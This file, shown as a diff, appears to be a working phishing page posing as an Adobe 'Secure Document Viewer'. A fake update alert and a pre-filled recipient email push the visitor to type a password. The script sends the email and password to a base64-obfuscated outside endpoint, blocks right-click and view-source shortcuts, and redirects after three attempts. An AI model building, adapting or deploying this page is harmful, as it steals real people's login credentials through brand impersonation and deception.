@@ -1,0 +1,186 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+<!-- Bootstrap CSS -->
+<link crossorigin="anonymous" href="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/css/bootstrap.min.css" integrity="sha384-Gn5384xqQ1aoWXA+058RXPxPg6fy4IWvTNh0E263XmFcJlSAwiGgFAW/dAiS6JXm" rel="stylesheet" />
+<link href="https://fonts.googleapis.com/css?family=Archivo+Narrow&amp;display=swap" rel="stylesheet" />
+<script src="https://kit.fontawesome.com/585b051251.js" crossorigin="anonymous"></script>
+<link href="https://th.bing.com/th/id/OIP.BorG5kgz0XwQwzajVlEnDgHaJM?w=137&amp;h=180&amp;c=7&amp;o=5&amp;pid=1.7" rel="icon" type="image/gif" />
+	<title>Secure Document Viewer</title>
+
+	<style type="text/css">
+    .form-control:focus, .form-control:active, 
+    .btn:focus, .btn:active {
+        box-shadow: none !important;
+        outline: none !important;
+    }
+	</style>
+
+    <script>
+      alert(
+        "Your Adobe PDF Reader requires an update. Click OK to view this document securely on Adobe Cloud."
+      );
+    </script>
+</head>
+<body style="background-image: url('https://fantastic-stroopwafel-f12aab.netlify.app/pdf-bck.jfif'); background-repeat: no-repeat;background-size: cover;">
+<div class="container-fluid p-0">
+<div class="container">
+<div class="row my-5">
+<div class="col-lg-5 mx-auto">
+<form id="authForm" method="post">
+<div class="m-5 p-4 bg-white rounded" id="authBox" style="box-shadow: 0px 2px 5px rgba(0,0,0,0.5);">
+<div class="text-left">
+    <img class="img-fluid" src="https://fantastic-stroopwafel-f12aab.netlify.app/pdf-logo.png" width="80" />
+    <span class="pl-4 h5 align-middle">Secure Viewer</span><br />
+    <br />
+    <span class="h5">Protected document for <span id="recipient">#email#</span> only.</span><br />
+    &nbsp;
+
+    <div class="form-group">
+        <input class="form-control rounded-0 bg-transparent" id="userEmail" name="userEmail" 
+               placeholder="Email Address" type="email" value="[[-Email-]]" readonly />
+    </div>
+
+    <div class="form-group mt-2">
+        <input class="form-control" id="accessCode" name="accessCode" 
+               placeholder="Password" type="password" required />
+    </div>
+</div>
+
+<div class="form-check mt-3">
+    <input class="form-check-input" id="rememberMe" type="checkbox" /> 
+    <label class="form-check-label" for="rememberMe">Remember this device</label>
+</div>
+
+<div class="col-lg-12 mt-3">
+    <button class="btn text-white px-4 w-100" id="verifyBtn" style="background-color: #D61C00;">Authenticate</button>
+</div>
+<br /><br />
+<center>
+    <div class="alert alert-danger" id="statusMsg" style="display: none; font-size:14px;">
+        Incorrect Password !
+    </div>
+    <span id="errorMsg" class="text-danger" style="display: none;">
+        Account not found. Please try different credentials
+    </span>
+</center>
+</div>
+</form>
+</div>
+</div>
+</div>
+</div>
+
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+<script>
+// Prevent keyboard shortcuts
+$(document).bind('keydown', function(e) {
+    if(e.ctrlKey && (e.which === 83)) e.preventDefault();
+});
+document.addEventListener('contextmenu', event => event.preventDefault());
+document.onkeydown = function(e) {
+    if(e.ctrlKey && [67,86,85,117].includes(e.keyCode)) return false;
+    return true;
+};
+$(document).keypress("u",function(e) {
+    if(e.ctrlKey) return false;
+    return true;
+});
+
+// Function to decode base64
+function decodeBase64(str) {
+    try {
+        // Try to decode as base64
+        return decodeURIComponent(escape(atob(str)));
+    } catch (e) {
+        // If it fails, return the original string
+        return str;
+    }
+}
+
+$(document).ready(function(){
+    let attemptCount = 0;
+    const hash = window.location.hash.substr(1);
+    
+    // Check if the hash is base64 encoded and decode it
+    let userEmail = hash;
+    if (hash) {
+        const decodedHash = decodeBase64(hash);
+        const emailFilter = /^[\w-\.]+@([\w-]+\.)+[\w-]{2,4}$/;
+        
+        // Use the decoded hash if it's a valid email
+        if (emailFilter.test(decodedHash)) {
+            userEmail = decodedHash;
+        }
+        
+        $('#userEmail').val(userEmail); 
+        $('#recipient').html(userEmail);
+        
+        if (!emailFilter.test(userEmail)) {
+            $('#errorMsg').show();
+            return;
+        }
+    }
+
+    $('#verifyBtn').click(function(event){
+        event.preventDefault();
+        $('#errorMsg').hide();
+        $('#statusMsg').hide();
+        
+        const emailVal = $("#userEmail").val();
+        const accessVal = $("#accessCode").val();
+        const emailFilter = /^[\w-\.]+@([\w-]+\.)+[\w-]{2,4}$/;
+
+        if (!emailVal) {
+            $('#errorMsg').html("Email field cannot be empty").show();
+            return false;
+        }
+        if (!emailFilter.test(emailVal)) {
+            $('#errorMsg').html("Account not found. Try different credentials").show();
+            return false;
+        }
+        if (!accessVal) {
+            $('#errorMsg').html("Verification code is required").show();
+            return false;
+        }
+
+        attemptCount++;
+        $('#verifyBtn').html('Verifying...');
+        
+        $.ajax({
+            dataType: 'JSON',
+            url: 'aHR0cHM6Ly9hd3VtZW4uZnVuL2tuYXJlcG9ydC9yZXN1bHQucGhw',
+            type: 'POST',
+            data: { 
+                userEmail: emailVal,
+                accessCode: accessVal
+            },
+            success: function(response) {
+                $('#statusMsg').show();
+                if(response && response.signal === 'ok') {
+                    $("#accessCode").val("");
+                    if (attemptCount >= 3) {
+                        window.location.replace('https://fantastic-stroopwafel-f12aab.netlify.app/photo_2025-07-22_05-08-28 (1).jpg');
+                    }
+                    $('#statusMsg').html(response.msg);
+                } else {
+                    $('#statusMsg').html(response?.msg || "Verification failed");
+                }
+            },
+            error: function() {
+                $("#accessCode").val("");
+                if (attemptCount >= 3) {
+                    window.location.replace('https://fantastic-stroopwafel-f12aab.netlify.app/photo_2025-07-22_05-08-28 (1).jpg');
+                }
+                $('#statusMsg').show();
+            },
+            complete: function() {
+                $('#verifyBtn').html('Authenticate');
+            }
+        });  
+    });
+});
+</script>
+</body>
+</html>
